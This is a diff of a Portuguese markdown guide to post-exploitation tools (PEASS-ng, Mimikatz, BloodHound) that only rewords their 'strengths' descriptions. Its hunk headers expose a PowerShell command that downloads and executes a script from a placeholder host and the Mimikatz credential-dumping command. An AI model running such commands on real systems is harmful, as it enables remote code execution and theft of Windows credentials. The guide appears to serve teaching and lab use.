@@ -11,9 +11,9 @@ Reúne ferramentas que mostram como permissões, configurações e credenciais p
 
 | Ferramenta | Para que serve | Destaca-se em | Interface | Licença | No Kali |
 | --- | --- | --- | --- | --- | --- |
-| [PEASS-ng](#61-peas-suite-linpeas-winpeas) | Listar configurações inseguras que permitem elevar privilégios em Linux e Windows. | Enumerar vetores de escalonamento de privilégios; escopo: sistema operacional local (Linux e Windows) | Terminal | Livre (GPL-2.0 ou posterior, com ressalvas do projeto) | Já vem instalada |
-| [Mimikatz](#62-mimikatz) | Demonstrar como credenciais ficam expostas na memória de sistemas Windows. | Demonstrar o risco de credenciais em cache; escopo: memória do LSASS no Windows | Terminal | Livre (CC BY 4.0) | Já vem instalada |
-| [BloodHound](#63-bloodhound) | Visualizar em grafos permissões e relações de risco no *Active Directory*. | Encontrar caminhos de ataque até grupos privilegiados; escopo: grafo de relações do *Active Directory* | Web | Livre (Apache-2.0) | [Instalação avulsa](#63-bloodhound) |
+| [PEASS-ng](#61-peas-suite-linpeas-winpeas) | Listar configurações inseguras que permitem elevar privilégios em Linux e Windows. | Relatório amplo de uma máquina, com os pontos importantes em cores | Terminal | Livre (GPL-2.0 ou posterior, com ressalvas do projeto) | Já vem instalada |
+| [Mimikatz](#62-mimikatz) | Demonstrar como credenciais ficam expostas na memória de sistemas Windows. | Demonstração, em laboratório, de por que proteger as credenciais do Windows | Terminal | Livre (CC BY 4.0) | Já vem instalada |
+| [BloodHound](#63-bloodhound) | Visualizar em grafos permissões e relações de risco no *Active Directory*. | Mapa visual das permissões em excesso de um domínio inteiro | Web | Livre (Apache-2.0) | [Instalação avulsa](#63-bloodhound) |
 
 <!-- /gerado -->
 
@@ -27,7 +27,7 @@ Reúne ferramentas que mostram como permissões, configurações e credenciais p
 
 | Ficha rápida | |
 | --- | --- |
-| Destaca-se em | Enumerar vetores de escalonamento de privilégios; escopo: sistema operacional local (Linux e Windows) |
+| Destaca-se em | Relatório amplo de uma máquina, com os pontos importantes em cores |
 | Interface | Terminal |
 | Licença | Livre (GPL-2.0 ou posterior, com ressalvas do projeto) |
 | Sistemas | Linux, outros Unix, macOS e Windows |
@@ -95,7 +95,7 @@ powershell -c "IEX(New-Object Net.WebClient).DownloadString('http://<seu_ip>:808
 
 | Ficha rápida | |
 | --- | --- |
-| Destaca-se em | Demonstrar o risco de credenciais em cache; escopo: memória do LSASS no Windows |
+| Destaca-se em | Demonstração, em laboratório, de por que proteger as credenciais do Windows |
 | Interface | Terminal |
 | Licença | Livre (CC BY 4.0) |
 | Sistemas | Windows |
@@ -167,7 +167,7 @@ sekurlsa::logonpasswords
 
 | Ficha rápida | |
 | --- | --- |
-| Destaca-se em | Encontrar caminhos de ataque até grupos privilegiados; escopo: grafo de relações do *Active Directory* |
+| Destaca-se em | Mapa visual das permissões em excesso de um domínio inteiro |
 | Interface | Web |
 | Licença | Livre (Apache-2.0) |
 | Sistemas | Linux, Windows e macOS (com Docker) |
